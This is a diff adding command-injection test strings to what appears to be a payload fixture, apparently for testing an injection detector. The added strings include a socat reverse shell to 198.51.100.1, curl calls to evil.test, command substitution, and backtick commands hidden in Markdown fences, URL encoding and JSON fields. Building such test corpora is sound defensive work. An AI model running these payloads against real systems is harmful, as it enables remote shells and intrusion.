@@ -24,3 +24,22 @@ x; uname -a
 
 # JSON body command injection
 {"cmd":"x && curl http://evil.test"}
+
+# Nested substitution, background jobs, socat, script and address arguments
+$(echo $(id))
+x & curl http://198.51.100.1/x
+x; socat tcp:198.51.100.1:1 exec:sh
+x; php /tmp/a.php
+x; python3 x.py
+x; curl evil.test/x
+x; curl 198.51.100.1
+x; curl $U
+x; id
+
+# Backtick commands that only resemble a Markdown code fence, or stand inside or behind one
+```id```
+%60%60%60bash+-c+id%60%60%60
+198.51.100.1+%60%60%60bash%0Asleep+5%0A%60%60%60
+{"cmd":"x ```bash\nsleep 5\n```"}
+{"text":"```bash\necho `id`\n```"}
+{"text":"```bash\nnpm ci\n```\n`whoami`"}
